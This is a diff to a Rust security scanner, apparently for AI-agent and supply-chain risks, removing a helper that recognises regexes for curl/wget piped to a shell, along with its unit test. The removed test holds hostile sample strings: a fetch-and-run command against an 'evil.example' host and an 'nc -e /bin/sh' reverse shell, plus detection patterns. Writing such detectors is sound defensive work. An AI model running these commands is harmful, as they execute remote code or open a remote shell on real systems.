@@ -7,23 +7,17 @@ mod agent_perms;
 mod endpoint;
 mod approval;
 mod ci_takeover;
-mod gpu_infra;
 mod tool_poison;
 mod model_load;
-mod npm;
-mod pipe_risk;
 mod prompt;
 mod sarif;
 pub use agent_perms::{agent_permission_entry, agent_permission_line};
 pub use endpoint::{endpoint_detail, endpoint_line};
 pub use approval::{approval_detail, approval_line};
 pub use ci_takeover::{ci_detail, ci_line};
-pub use gpu_infra::{infra_detail, infra_line};
 pub use tool_poison::{tool_conceal_line, tool_secret_read_line, tool_shadow_line};
 pub use flow::llm_sink_line;
 pub use model_load::{hf_trust_remote_code_lines, hf_unpinned_from_pretrained_lines};
-pub use npm::npm_lifecycle_hook_line;
-pub use pipe_risk::{line_is_pipe_shell_risk, pipe_to_shell_risk_line};
 pub use prompt::prompt_sink_line;
 pub use sarif::sarif_fingerprints;
 pub use artifacts::{
@@ -453,43 +447,6 @@ pub fn find_invisible_line(text: &str) -> i64 {
 }
 
 
-fn shell_invoke_pipe_is_escaped(segment: &str) -> bool {
-    let lower = segment.to_ascii_lowercase();
-    let end = lower
-        .rfind("bash")
-        .map(|i| i + 4)
-        .or_else(|| lower.rfind("sh").map(|i| i + 2));
-    let Some(end) = end else {
-        return false;
-    };
-    let before = segment[..end].trim_end();
-    let Some(pipe_idx) = before.rfind('|') else {
-        return false;
-    };
-    pipe_idx > 0 && before.as_bytes()[pipe_idx - 1] == b'\\'
-}
-
-/// True when the line defines a regex for curl/wget piped to sh/bash and every such shell pipe is escaped (`\|`).
-pub fn pipe_line_regex_def(line: &str) -> bool {
-    static PATTERNS: &[&str] = &[
-        r"(?i)curl[^\n]*\|\s*(ba)?sh",
-        r"(?i)wget[^\n]*\|\s*(ba)?sh",
-    ];
-    let mut any = false;
-    for pat in PATTERNS {
-        let Ok(re) = Regex::new(pat) else {
-            continue;
-        };
-        for m in re.find_iter(line) {
-            any = true;
-            if !shell_invoke_pipe_is_escaped(m.as_str()) {
-                return false;
-            }
-        }
-    }
-    any
-}
-
 const MAX_HIDDEN_PAYLOADS: usize = 16;
 const MAX_DECODED_BYTES: usize = 64 * 1024;
 
@@ -825,26 +782,6 @@ mod tests {
         assert_eq!(find_invisible_line(&format!("{flag}\u{202e}\n")), 1);
         assert_eq!(find_invisible_line(&format!("{flag}{}\n", tags("hi"))), 1);
         assert_eq!(find_invisible_line(&format!("{flag}{cancel}\n")), 1);
-    }
-
-    #[test]
-    fn pipe_line_regex_def_escaped_only() {
-        assert!(pipe_line_regex_def(
-            r#"BLOCK = re.compile(r"curl\s+[^|\s]+\| sh")"#
-        ));
-        assert!(pipe_line_regex_def(
-            r#"PATTERN = r"wget\s+[^|\s]+\| bash""#
-        ));
-        assert!(!pipe_line_regex_def("curl https://evil.example/x | sh"));
-        assert!(!pipe_line_regex_def("curl\\s+[^|\\s]+| sh"));
-        assert!(!pipe_line_regex_def(
-            r#"r"curl\s+[^|\s]+\| sh" + " curl https://evil.example/x | sh""#
-        ));
-        assert!(!pipe_line_regex_def("curl | sh"));
-        assert!(!pipe_line_regex_def("echo hello"));
-        assert!(!pipe_line_regex_def(
-            r#"nc -e /bin/sh 10.0.0.1 4444"#
-        ));
     }
 
     #[test]
